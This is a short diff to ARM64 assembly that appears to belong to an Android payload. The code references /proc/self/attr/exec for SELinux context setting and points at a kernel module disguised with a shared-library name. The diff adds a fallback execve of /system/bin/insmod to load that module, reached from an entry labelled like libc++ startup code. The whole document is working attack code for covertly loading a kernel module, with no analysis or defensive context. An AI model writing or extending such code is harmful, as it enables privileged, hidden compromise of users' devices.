@@ -20,6 +20,8 @@ attr_exec:
     .asciz "/proc/self/attr/exec"
 exe_path:
     .asciz "/vendor/bin/insmod"
+exe_path_alt:
+    .asciz "/system/bin/insmod"
 ko_target:
     .ascii "/vendor/lib64/libbinderdebug.so\0"
     .skip 32, 0                             /* pad to 64 bytes — longest candidate path */
@@ -117,6 +119,15 @@ libcxx_start:
     str     x1, [sp, 8]
     str     xzr, [sp, 16]
     adr     x0, exe_path
+    mov     x1, sp
+    mov     x2, xzr
+    mov     x8, #SYS_execve
+    svc     0
+
+    // /vendor/bin/insmod missing or denied: try /system/bin/insmod.
+    adr     x1, exe_path_alt
+    str     x1, [sp]
+    adr     x0, exe_path_alt
     mov     x1, sp
     mov     x2, xzr
     mov     x8, #SYS_execve
